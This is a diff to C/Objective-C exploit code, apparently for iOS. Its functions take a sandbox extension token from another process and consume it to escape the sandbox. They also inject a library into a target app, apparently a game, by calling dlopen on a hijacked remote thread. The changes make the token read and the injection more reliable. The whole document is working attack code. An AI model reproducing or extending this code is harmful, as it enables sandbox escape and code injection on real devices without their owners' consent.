@@ -160,13 +160,22 @@ int escape_sbx_demo2_in_session(void) {
         return -1;
     }
 
-    char token[0x4000];
-    memset(token, 0, 0x4000);
-    if (!remote_read(tokenRemote, token, 0x4000)) {
-        do_remote_call_stable(100, "free", tokenRemote, 0, 0, 0, 0, 0, 0, 0);
-        return -1;
+    char token[0x1000];
+    BOOL gotToken = NO;
+    const uint64_t trySizes[] = { 0x1000, 0x800, 0x400, 0x200, 0x100, 0x40 };
+    for (size_t i = 0; i < sizeof(trySizes) / sizeof(trySizes[0]); i++) {
+        memset(token, 0, sizeof(token));
+        if (!remote_read(tokenRemote, token, trySizes[i])) continue;
+        token[sizeof(token) - 1] = '\0';
+        if (token[0] != '\0') {
+            gotToken = YES;
+            break;
+        }
     }
     do_remote_call_stable(100, "free", tokenRemote, 0, 0, 0, 0, 0, 0, 0);
+    if (!gotToken) {
+        return -1;
+    }
 
     printf("[SBX] Token received; consuming in-process.\n");
     int64_t handle = sandbox_extension_consume(token);
@@ -386,8 +395,8 @@ static void benchl_flow(void) {
         destroy_remote_call();
         return;
     }
-    // Sử dụng RTLD_LAZY (0) để tránh crash symbol binding tức immédiat
-    uint64_t handle = do_remote_call_stable(30, "dlopen", pathMem, 0, 0, 0, 0, 0, 0, 0);
+    // RTLD_LAZY (1 on Darwin) so symbols bind on demand, never eagerly.
+    uint64_t handle = do_remote_call_stable(30, "dlopen", pathMem, (uint64_t)RTLD_LAZY, 0, 0, 0, 0, 0, 0);
     benchl_log(@"remote dlopen -> 0x%llx", handle);
     if (handle) {
         do_remote_call_stable(5, "free", pathMem, 0, 0, 0, 0, 0, 0, 0);
@@ -400,7 +409,11 @@ static void benchl_flow(void) {
                 benchl_log(@"dlerror: %s", buf);
             }
         }
+        do_remote_call_stable(5, "free", pathMem, 0, 0, 0, 0, 0, 0, 0);
     }
+    // Detach the hijacked thread as soon as dlopen returns; a live remote
+    // call session inside the game is not needed after this point.
+    destroy_remote_call();
     benchl_log(@"=== flow end ===");
 }
 
